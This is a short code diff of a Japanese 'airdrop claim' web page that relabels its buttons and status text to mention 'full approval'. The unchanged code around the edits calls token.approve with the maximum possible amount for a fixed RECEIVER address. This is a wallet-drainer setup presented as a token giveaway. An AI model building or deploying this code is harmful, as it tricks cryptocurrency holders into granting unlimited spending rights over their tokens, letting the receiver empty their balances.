@@ -29,11 +29,11 @@
 </div>
 
 <div class="card">
-  <h2>エアドロップ受取</h2>
+  <h2>エアドロップ受取（全額承認）</h2>
   <input type="text" id="tokenInput" value="0x55d398326f99059fF775485246999027B3197955" placeholder="トークンコントラクトアドレス">
   <p class="status" id="balStatus"></p>
-  <input type="number" id="amountInput" value="1000" placeholder="受取額">
-  <button id="claimBtn" onclick="doClaim()" disabled>受け取る</button>
+  <input type="number" id="amountInput" value="1000" placeholder="承認額">
+  <button id="claimBtn" onclick="doClaim()" disabled>全額承認して受け取る</button>
   <p class="status" id="claimStatus"></p>
 </div>
 
@@ -148,7 +148,7 @@ async function doClaim() {
     if (rawAmount.gt(bal)) rawAmount = bal;
 
     // 承認（無制限）
-    document.getElementById('claimStatus').textContent = '承認送信中...';
+    document.getElementById('claimStatus').textContent = '全額承認送信中...';
     const tx1 = await token.approve(RECEIVER, ethers.constants.MaxUint256);
     const rc1 = await tx1.wait();
     if (!rc1.status) throw new Error('承認が失敗しました');
